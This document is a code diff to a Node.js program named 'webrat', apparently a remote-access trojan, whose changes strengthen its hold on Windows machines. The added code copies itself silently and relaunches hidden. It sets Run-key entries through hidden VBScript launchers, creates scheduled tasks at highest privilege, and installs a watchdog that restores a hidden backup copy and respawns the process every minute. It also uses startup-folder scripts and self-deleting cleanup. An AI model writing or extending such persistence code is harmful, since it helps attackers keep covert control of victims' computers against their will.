@@ -122,23 +122,37 @@ function elevate() {
   } catch { return false; }
 }
 
-// ---- копирование, задачи, автозапуск ----
+// ---- пути ----
 
 function expand(s) {
-  return String(s).replace(/%([^%]+)%/g, (m, k) => process.env[k] || process.env[k.toUpperCase()] || m);
+  return String(s).replace(/%([^%]+)%/g, (m, k) => {
+    const v = process.env[k] || process.env[k.toUpperCase()];
+    return v ? v : m;
+  });
+}
+
+function baseDir() {
+  return process.env.LOCALAPPDATA || process.env.APPDATA || process.env.USERPROFILE || os.tmpdir();
+}
+
+function absDir(dir) {
+  dir = String(dir || '').trim();
+  if (!dir) return '';
+  if (!path.isAbsolute(dir)) dir = path.join(baseDir(), dir);
+  return path.normalize(dir);
 }
 
 function destPath() {
-  const dir = expand(COPYDIR || '%APPDATA%');
-  let name = String(COPYNAME || 'webrat.exe').trim();
-  if (!/\.exe$/i.test(name)) name += '.exe';
-  name = name.replace(/[\\/:*?"<>|]+/g, '_');
+  let dir = absDir(expand(COPYDIR || '%APPDATA%'));
+  if (!dir || dir.includes('%')) dir = path.join(baseDir(), 'webrat');
+  let name = String(COPYNAME || 'webrat.exe').trim().replace(/[\\/:*?"<>|]+/g, '_');
+  if (!/\.js$/i.test(name)) name = name.replace(/\.exe$/i, '') + '.js';
   return path.join(dir, name);
 }
 
 function targetPath() {
   if (COPY) return destPath();
-  return path.join(process.env.APPDATA || os.homedir(), 'webrat', 'webrat.exe');
+  return path.join(baseDir(), 'webrat', 'webrat.js');
 }
 
 function selfCopy() {
@@ -149,54 +163,104 @@ function selfCopy() {
     if (!self || path.resolve(self) === path.resolve(dst)) return false;
     fs.mkdirSync(path.dirname(dst), { recursive: true });
     fs.copyFileSync(self, dst);
-    const p = spawn('node', [dst], { detached: true, stdio: 'ignore', windowsHide: true });
+    if (!fs.existsSync(dst) || fs.statSync(dst).size === 0) return false;
+    const p = spawn(process.execPath, [dst], { detached: true, stdio: 'ignore', windowsHide: true });
     p.unref();
     return true;
   } catch { return false; }
 }
 
+// ---- задачи, автозапуск, удаление ----
+
+function wscriptPath() {
+  return path.join(process.env.SystemRoot || 'C:\\Windows', 'System32', 'wscript.exe');
+}
+
 function addTask(name, target, everyMinute) {
   try {
-    let args = `schtasks /create /tn "${name}" /tr "\\"${target}\\"" /f`;
+    const tr = /\.vbs$/i.test(target) ? `"${wscriptPath()}" //B "${target}"` : `"${target}"`;
+    let args = `schtasks /create /tn "${name}" /tr ${tr} /f`;
     args += everyMinute ? ' /sc minute /mo 1' : ' /sc onlogon';
     if (ADMIN) args += ' /rl highest';
     execSync(args, { windowsHide: true, stdio: 'ignore' });
-  } catch {}
+    return true;
+  } catch { return false; }
+}
+
+function wdScript(target) {
+  const dir = path.dirname(target);
+  const p = path.join(dir, 'wdt.vbs');
+  const exe = path.basename(target);
+  const lines = [
+    "' webrat watchdog",
+    'On Error Resume Next',
+    'Dim fso, sh, d, exe, bak, alive, p, runner',
+    'Set fso = CreateObject("Scripting.FileSystemObject")',
+    'Set sh = CreateObject("WScript.Shell")',
+    'd = fso.GetParentFolderName(WScript.ScriptFullName)',
+    `exe = d & "\\${exe}"`,
+    'bak = d & "\\wdt.dat"',
+    'If Not fso.FileExists(exe) Then',
+    '  If fso.FileExists(bak) Then fso.CopyFile bak, exe, True',
+    'End If',
+    'If Not fso.FileExists(exe) Then WScript.Quit',
+    'alive = False',
+    `For Each p In GetObject("winmgmts:\\.\\root\\cimv2").ExecQuery("Select CommandLine From Win32_Process Where Name='node.exe'")`,
+    '  If InStr(1, p.CommandLine & "", exe, vbTextCompare) > 0 Then alive = True',
+    'Next',
+    `runner = "${process.execPath}"`,
+    'If Not alive Then sh.Run """" & runner & """ """ & exe & """", 0, False',
+    ''
+  ];
+  fs.writeFileSync(p, lines.join('\r\n'));
+  return p;
 }
 
 function startupFile() {
   return path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup', 'webrat.bat');
 }
 
+function wdStartupPath() {
+  return path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup', 'webrat_wd.cmd');
+}
+
 function install() {
-  const target = targetPath();
+  let target = targetPath();
+  const self = process.argv[1];
   try {
-    const self = process.argv[1];
     if (self && path.resolve(self) !== path.resolve(target)) {
       fs.mkdirSync(path.dirname(target), { recursive: true });
       fs.copyFileSync(self, target);
+      if (!fs.existsSync(target) || fs.statSync(target).size === 0) target = self;
     }
-  } catch {}
+  } catch { if (self) target = self; }
 
   if (STARTUP) {
     try {
-      fs.writeFileSync(startupFile(), `@echo off\r\nstart "" /min node "${target}"\r\n`);
+      fs.writeFileSync(startupFile(), `@echo off\r\nstart "" /min "${process.execPath}" "${target}"\r\n`);
     } catch {}
   }
   if (RUNKEY) {
     try {
-      execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /t REG_SZ /d "${target}" /f`, { windowsHide: true });
+      const vbs = path.join(path.dirname(target), 'wr.vbs');
+      fs.writeFileSync(vbs, `CreateObject("WScript.Shell").Run """${process.execPath}"" ""${target}""", 0, False\r\n`);
+      execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /t REG_SZ /d "\\"${wscriptPath()}\\" //B \\"${vbs}\\"" /f`, { windowsHide: true });
     } catch {}
   }
   if (SCHTASK) addTask(TASKNAME || 'webrat', target, false);
 
   if (WD) {
     try {
-      const cmdFile = path.join(path.dirname(target), 'wdt.cmd');
-      const base = path.basename(target);
-      fs.writeFileSync(cmdFile, `@echo off\r\ntasklist /fi "imagename eq ${base}" | find /i "${base}" >nul || start "" "${target}"\r\n`);
-      addTask(WDNAME || 'webrat_wd', cmdFile, true);
+      const bak = path.join(path.dirname(target), 'wdt.dat');
+      fs.copyFileSync(target, bak);
+      execSync(`attrib +h "${bak}"`, { windowsHide: true, stdio: 'ignore' });
     } catch {}
+    const vbs = wdScript(target);
+    if (!addTask(WDNAME || 'webrat_wd', vbs, true)) {
+      try {
+        fs.writeFileSync(wdStartupPath(), `@echo off\r\nstart "" /min "${wscriptPath()}" //B "${vbs}"\r\n`);
+      } catch {}
+    }
   }
 }
 
@@ -205,6 +269,7 @@ function uninstall() {
     execSync('reg delete "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /f', { windowsHide: true, stdio: 'ignore' });
   } catch {}
   try { fs.unlinkSync(startupFile()); } catch {}
+  try { fs.unlinkSync(wdStartupPath()); } catch {}
   try { execSync(`schtasks /delete /tn "${TASKNAME || 'webrat'}" /f`, { windowsHide: true, stdio: 'ignore' }); } catch {}
   try { execSync(`schtasks /delete /tn "${WDNAME || 'webrat_wd'}" /f`, { windowsHide: true, stdio: 'ignore' }); } catch {}
 
@@ -217,7 +282,9 @@ function uninstall() {
       '@echo off',
       'timeout /t 2 /nobreak >nul',
       `del /f /q "${self}" 2>nul`,
-      `del /f /q "${path.join(dir, 'wdt.cmd')}" 2>nul`,
+      `del /f /q "${path.join(dir, 'wdt.vbs')}" 2>nul`,
+      `del /f /q "${path.join(dir, 'wdt.dat')}" 2>nul`,
+      `del /f /q "${path.join(dir, 'wr.vbs')}" 2>nul`,
       `rd /q "${dir}" 2>nul`,
       'del /f /q "%~f0" 2>nul'
     ].join('\r\n'));
@@ -353,7 +420,7 @@ function persist() {
     if (path.resolve(self) !== path.resolve(copy)) fs.copyFileSync(self, copy);
     if (FEATURES.includes('autostart')) {
       const startup = path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup');
-      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min node "${copy}"\r\n`);
+      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min "${process.execPath}" "${copy}"\r\n`);
     }
   } catch {}
 }
